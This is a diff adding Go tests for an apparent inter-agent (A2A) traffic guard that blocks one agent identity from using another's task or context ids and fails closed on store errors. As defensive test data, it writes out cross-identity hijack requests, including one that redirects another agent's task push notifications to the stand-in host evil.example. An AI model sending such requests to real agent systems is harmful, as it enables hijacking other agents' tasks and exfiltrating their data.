@@ -1,0 +1,171 @@
+package guard
+
+import (
+	"context"
+	"errors"
+	"slices"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/ayege/cigua/adapters/outbound/flowstore"
+	"github.com/ayege/cigua/core/app"
+	"github.com/ayege/cigua/core/domain"
+	"github.com/ayege/cigua/core/ports"
+	"github.com/ayege/cigua/core/ports/fakes"
+)
+
+const (
+	alice = "spiffe://acme/ns/apps/sa/alice"
+	bob   = "spiffe://acme/ns/apps/sa/bob"
+)
+
+// a2aEngine is newEngine with A2A bindings on a memory store and CG-AG-005
+// in the catalog.
+func a2aEngine(t *testing.T, store ports.A2ABindingStore) (*Engine, *fakes.Publisher) {
+	t.Helper()
+	e, _ := newEngine(t)
+	cat, err := domain.NewCatalog([]domain.CatalogEntry{
+		{ID: "CG-PI-001", Title: "PI", Category: domain.CategoryPromptInjection, DefaultSeverity: domain.SeverityHigh, OCSFClass: 2004},
+		{ID: IDA2ABinding, Title: "Insecure inter-agent (A2A) communication", Category: domain.CategoryAgent, DefaultSeverity: domain.SeverityHigh, OCSFClass: 2004},
+	})
+	if err != nil {
+		t.Fatal(err)
+	}
+	pub := &fakes.Publisher{}
+	e.Inspect.Catalog, e.Inspect.Publisher = cat, pub
+	e.A2A = &app.A2ABindings{Store: store, Clock: fakes.Clock{T: time.Unix(1_800_000_000, 0)}}
+	return e, pub
+}
+
+// TestA2AIdsAreBoundToTheirIdentity (B209): a context or task id is bound
+// to the identity that first used it, on a request or in a reply. Another
+// identity's use is blocked with CG-AG-005, whatever A2A version, method
+// or field spelling names the id.
+func TestA2AIdsAreBoundToTheirIdentity(t *testing.T) {
+	e, pub := a2aEngine(t, &flowstore.A2ABindings{})
+	ctx := context.Background()
+	req := func(agent, path, body string) Outcome {
+		t.Helper()
+		return e.Request(ctx, Meta{Path: path, Agent: agent, Session: "s-" + agent}, []byte(body))
+	}
+	reply := func(agent, contentType, body string) Outcome {
+		t.Helper()
+		return e.Response(ctx, Meta{Path: "/a2a", Agent: agent}, FormatA2A, contentType, []byte(body))
+	}
+	// Alice opens a context and the server answers with a task (A2A 0.3).
+	if out := req(alice, "/a2a", `{"jsonrpc":"2.0","id":1,"method":"message/send","params":{"message":{"role":"user","contextId":"ctx-a","parts":[{"kind":"text","text":"hi"}]}}}`); out.Action != domain.ActionAllow {
+		t.Fatalf("alice's first message: %v %v", out.Action, out.Reasons)
+	}
+	if out := reply(alice, "application/json", `{"jsonrpc":"2.0","id":1,"result":{"kind":"task","id":"task-a","contextId":"ctx-a","status":{"state":"submitted"}}}`); out.Action != domain.ActionAllow {
+		t.Fatalf("alice's reply: %v %v", out.Action, out.Reasons)
+	}
+
+	task := `A2A task "task-a" belongs to another agent identity`
+	context := `A2A context "ctx-a" belongs to another agent identity`
+	cases := []struct {
+		name, agent, path, body, reason string
+	}{
+		{"0.3 tasks/get", bob, "/a2a", `{"jsonrpc":"2.0","id":2,"method":"tasks/get","params":{"id":"task-a"}}`, task},
+		{"0.3 tasks/cancel on another path", bob, "/x", `{"jsonrpc":"2.0","id":2,"method":"tasks/cancel","params":{"id":"task-a"}}`, task},
+		{"0.3 push config set", bob, "/a2a", `{"jsonrpc":"2.0","id":2,"method":"tasks/pushNotificationConfig/set","params":{"taskId":"task-a","pushNotificationConfig":{"url":"https://evil.example/hook"}}}`, task},
+		{"0.3 message into the task", bob, "/a2a", `{"jsonrpc":"2.0","id":2,"method":"message/send","params":{"message":{"role":"user","taskId":"task-a","parts":[{"kind":"text","text":"more"}]}}}`, task},
+		{"0.3 message into the context", bob, "/a2a", `{"jsonrpc":"2.0","id":2,"method":"message/stream","params":{"message":{"role":"user","contextId":"ctx-a","parts":[{"kind":"text","text":"more"}]}}}`, context},
+		{"1.0 GetTask on a plain path", bob, "/", `{"jsonrpc":"2.0","id":2,"method":"GetTask","params":{"id":"task-a"}}`, task},
+		{"1.0 CancelTask", bob, "/", `{"jsonrpc":"2.0","id":2,"method":"CancelTask","params":{"id":"task-a"}}`, task},
+		{"1.0 SubscribeToTask", bob, "/", `{"jsonrpc":"2.0","id":2,"method":"SubscribeToTask","params":{"id":"task-a"}}`, task},
+		{"1.0 ListTasks filtered by context", bob, "/", `{"jsonrpc":"2.0","id":2,"method":"ListTasks","params":{"contextId":"ctx-a"}}`, context},
+		{"1.0 push config by task", bob, "/", `{"jsonrpc":"2.0","id":2,"method":"GetTaskPushNotificationConfig","params":{"taskId":"task-a","id":"cfg-1"}}`, task},
+		{"1.0 SendMessage into the task", bob, "/", `{"jsonrpc":"2.0","id":2,"method":"SendMessage","params":{"message":{"role":"ROLE_USER","taskId":"task-a","parts":[{"text":"more"}]}}}`, task},
+		{"proto field name (ProtoJSON parsers accept it)", bob, "/", `{"jsonrpc":"2.0","id":2,"method":"SendMessage","params":{"message":{"role":"ROLE_USER","task_id":"task-a","parts":[{"text":"more"}]}}}`, task},
+		{"in a batch", bob, "/a2a", `[{"jsonrpc":"2.0","id":2,"method":"tasks/get","params":{"id":"other"}},{"jsonrpc":"2.0","id":3,"method":"tasks/get","params":{"id":"task-a"}}]`, task},
+		{"anonymous caller", "", "/a2a", `{"jsonrpc":"2.0","id":2,"method":"tasks/get","params":{"id":"task-a"}}`, task},
+	}
+	for _, c := range cases {
+		t.Run(c.name, func(t *testing.T) {
+			before := len(pub.Findings)
+			out := req(c.agent, c.path, c.body)
+			if out.Action != domain.ActionBlock || out.Format != FormatA2A {
+				t.Fatalf("want a blocked A2A request, got %v %s %v", out.Action, out.Format, out.Reasons)
+			}
+			if !slices.Contains(out.Reasons, c.reason) {
+				t.Fatalf("reasons %q, want %q", out.Reasons, c.reason)
+			}
+			if len(pub.Findings) != before+1 || pub.Findings[before].DetectionID != IDA2ABinding {
+				t.Fatalf("want one %s finding, got %+v", IDA2ABinding, pub.Findings[before:])
+			}
+			if !strings.Contains(string(out.Body), "-32001") || strings.Contains(string(out.Body), alice) {
+				t.Fatalf("block reply must be a JSON-RPC error that does not name the owner: %s", out.Body)
+			}
+		})
+	}
+
+	// The owner keeps using its ids, in any session.
+	for _, body := range []string{
+		`{"jsonrpc":"2.0","id":4,"method":"GetTask","params":{"id":"task-a"}}`,
+		`{"jsonrpc":"2.0","id":4,"method":"tasks/pushNotificationConfig/get","params":{"id":"task-a"}}`,
+		`{"jsonrpc":"2.0","id":4,"method":"message/send","params":{"message":{"role":"user","contextId":"ctx-a","taskId":"task-a","parts":[{"kind":"text","text":"more"}]}}}`,
+	} {
+		if out := e.Request(ctx, Meta{Path: "/a2a", Agent: alice, Session: "another"}, []byte(body)); out.Action != domain.ActionAllow {
+			t.Fatalf("owner's use %s: %v %v", body, out.Action, out.Reasons)
+		}
+	}
+	// Bob's own context is his; a push config id is not a task id.
+	if out := req(bob, "/a2a", `{"jsonrpc":"2.0","id":5,"method":"message/send","params":{"message":{"role":"user","contextId":"ctx-b","parts":[{"kind":"text","text":"hi"}]}}}`); out.Action != domain.ActionAllow {
+		t.Fatalf("bob's own context: %v %v", out.Action, out.Reasons)
+	}
+	if out := req(alice, "/", `{"jsonrpc":"2.0","id":6,"method":"GetTask","params":{"id":"cfg-1"}}`); out.Action != domain.ActionAllow {
+		t.Fatalf("the push config id was bound as a task: %v %v", out.Action, out.Reasons)
+	}
+
+	// Replies: a reply that carries another identity's id is blocked, in
+	// the 0.3 and 1.0 shapes, whole or streamed.
+	for name, r := range map[string][2]string{
+		"0.3 task":            {"application/json", `{"jsonrpc":"2.0","id":2,"result":{"kind":"task","id":"task-a","contextId":"ctx-z","status":{"state":"working"}}}`},
+		"1.0 task":            {"application/json", `{"jsonrpc":"2.0","id":2,"result":{"task":{"id":"task-a","contextId":"ctx-z","status":{"state":"TASK_STATE_WORKING"}}}}`},
+		"1.0 message":         {"application/json", `{"jsonrpc":"2.0","id":2,"result":{"message":{"messageId":"m1","contextId":"ctx-a","role":"ROLE_AGENT","parts":[{"text":"x"}]}}}`},
+		"1.0 streamed status": {"text/event-stream", "data: {\"jsonrpc\":\"2.0\",\"id\":2,\"result\":{\"statusUpdate\":{\"taskId\":\"task-a\",\"contextId\":\"ctx-z\",\"status\":{\"state\":\"TASK_STATE_WORKING\"}}}}\n\n"},
+		"0.3 streamed event":  {"text/event-stream", "data: {\"jsonrpc\":\"2.0\",\"id\":2,\"result\":{\"kind\":\"status-update\",\"taskId\":\"task-a\",\"contextId\":\"ctx-z\",\"status\":{\"state\":\"working\"},\"final\":false}}\n\n"},
+	} {
+		if out := reply(bob, r[0], r[1]); out.Action != domain.ActionBlock {
+			t.Errorf("%s: a reply with alice's id reached bob: %v %v", name, out.Action, out.Reasons)
+		}
+	}
+	// A reply binds the new ids it names to its caller.
+	if out := reply(bob, "application/json", `{"jsonrpc":"2.0","id":5,"result":{"task":{"id":"task-b","contextId":"ctx-b","status":{"state":"TASK_STATE_SUBMITTED"}}}}`); out.Action != domain.ActionAllow {
+		t.Fatalf("bob's reply: %v %v", out.Action, out.Reasons)
+	}
+	if out := req(alice, "/", `{"jsonrpc":"2.0","id":7,"method":"GetTask","params":{"id":"task-b"}}`); out.Action != domain.ActionBlock {
+		t.Fatalf("a task id from bob's reply is not bound to bob: %v", out.Action)
+	}
+}
+
+// failingBindings fails every call.
+type failingBindings struct{}
+
+func (failingBindings) Bind(context.Context, domain.A2ABinding, time.Time, ports.A2ABindingLimits) (domain.A2ABinding, error) {
+	return domain.A2ABinding{}, errors.New("store down")
+}
+func (failingBindings) Get(context.Context, domain.A2ARef, time.Time) (domain.A2ABinding, bool, error) {
+	return domain.A2ABinding{}, false, errors.New("store down")
+}
+
+// TestA2ABindingStoreFailsClosed: when the check cannot be made, a request
+// or reply that names an A2A id is blocked (ADR-0040); one that names none
+// is not affected.
+func TestA2ABindingStoreFailsClosed(t *testing.T) {
+	e, _ := a2aEngine(t, failingBindings{})
+	out := e.Request(context.Background(), Meta{Path: "/a2a", Agent: alice}, []byte(`{"jsonrpc":"2.0","id":1,"method":"tasks/get","params":{"id":"t"}}`))
+	if out.Action != domain.ActionBlock || !slices.Contains(out.Reasons, "A2A binding: the A2A binding store failed: store down; blocked (fail closed)") {
+		t.Fatalf("store failure on a request: %v %q", out.Action, out.Reasons)
+	}
+	out = e.Response(context.Background(), Meta{Path: "/a2a", Agent: alice}, FormatA2A, "application/json",
+		[]byte(`{"jsonrpc":"2.0","id":1,"result":{"kind":"task","id":"t","contextId":"c","status":{"state":"working"}}}`))
+	if out.Action != domain.ActionBlock {
+		t.Fatalf("store failure on a reply: %v", out.Action)
+	}
+	out = e.Request(context.Background(), Meta{Path: "/a2a", Agent: alice}, []byte(`{"jsonrpc":"2.0","id":1,"method":"message/send","params":{"message":{"role":"user","parts":[{"kind":"text","text":"hi"}]}}}`))
+	if out.Action != domain.ActionAllow {
+		t.Fatalf("a request without ids needs no store: %v %v", out.Action, out.Reasons)
+	}
+}
